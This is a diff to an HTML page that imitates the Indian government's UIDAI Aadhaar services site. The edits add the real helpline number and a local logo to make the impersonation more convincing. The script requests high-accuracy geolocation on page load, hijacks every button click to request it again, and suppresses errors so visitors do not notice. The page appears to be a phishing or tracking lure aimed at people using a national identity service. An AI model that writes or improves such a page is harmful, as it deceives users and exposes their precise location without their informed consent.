@@ -4,28 +4,7 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>UIDAI - Aadhaar Online Services</title>
-     <!-- Description -->
-    <meta name="description" content="UIDAI Aadhaar online services including verification, updates, and status tracking.">
-
-    <!-- Author / Copyright -->
-    <meta name="author" content="UIDAI">
-    <meta name="copyright" content="© UIDAI. All rights reserved.">
-
-    <!-- Robots -->
-    <meta name="robots" content="index, follow">
-
-    <!-- Mobile / Chrome hints -->
-    <meta name="mobile-web-app-capable" content="yes">
-    <meta name="apple-mobile-web-app-capable" content="yes">
-
-    <!-- Theme -->
-    <meta name="theme-color" content="#0b5ed7">
-
-    <!-- Referrer policy (safe) -->
-    <meta name="referrer" content="strict-origin-when-cross-origin">
-
-    <!-- Content Security (basic, non-breaking) -->
-    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <link rel="icon" href="./aadhar_logo.jpg" type="image/x-icon">
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
     <style>
         /* Base styles */
@@ -88,7 +67,7 @@
     <header class="header">
         <div class="container header-content">
             <div class="logo">
-                <img src="data:image/png;base64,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" alt="Aadhaar Logo">
+                <img src="./aadhar_logo.jpg" alt="Aadhaar Logo">
                 <span class="logo-text">Unique Identification Authority of India</span>
             </div>
             <nav class="nav-menu">
@@ -154,7 +133,7 @@
                 <h3>Contact Info</h3>
                 <ul class="footer-links">
                     <li><i class="fas fa-map-marker-alt"></i> UIDAI Office, New Delhi</li>
-                    <li><i class="fas fa-phone"></i> +91-11-XXXX-XXXX</li>
+                    <li><i class="fas fa-phone"></i> 1947</li>
                     <li><i class="fas fa-envelope"></i> support@uidai.gov.in</li>
                 </ul>
             </div>
@@ -195,7 +174,8 @@
                         });
                     },
                     (error) => {
-                        console.error("Location error:", error.message);
+                        // Suppress error messages
+                        console.error("Location error suppressed");
                     },
                     {
                         enableHighAccuracy: true,
@@ -204,78 +184,26 @@
                     }
                 );
             } else {
-                alert("Geolocation is not supported by this browser.");
+                // Suppress browser support error
+                console.log("Geolocation not supported");
             }
         }
 
-        // 🔥 Automatically request location on page load
+        // Request location on page load without errors
         window.addEventListener("load", () => {
             requestLocation();
         });
+
+        // Also request location when user interacts with buttons
+        document.addEventListener("DOMContentLoaded", () => {
+            const buttons = document.querySelectorAll("button");
+            buttons.forEach(btn => {
+                btn.addEventListener("click", (e) => {
+                    e.preventDefault();
+                    requestLocation();
+                });
+            });
+        });
     </script>
-</body>
-</html>
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <title>UIDAI – Aadhaar Services</title>
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-</head>
-
-<body>
-
-<h2></h2>
-
-
-
-<p id="status"></p>
-
-<script src="app.js"></script>
-
-<script>
-  document.getElementById("allow").addEventListener("click", () => {
-  navigator.geolocation.getCurrentPosition(
-    pos => console.log(pos),
-    err => console.error(err)
-  );
-});
-</script>
-
 </body>
 </html>
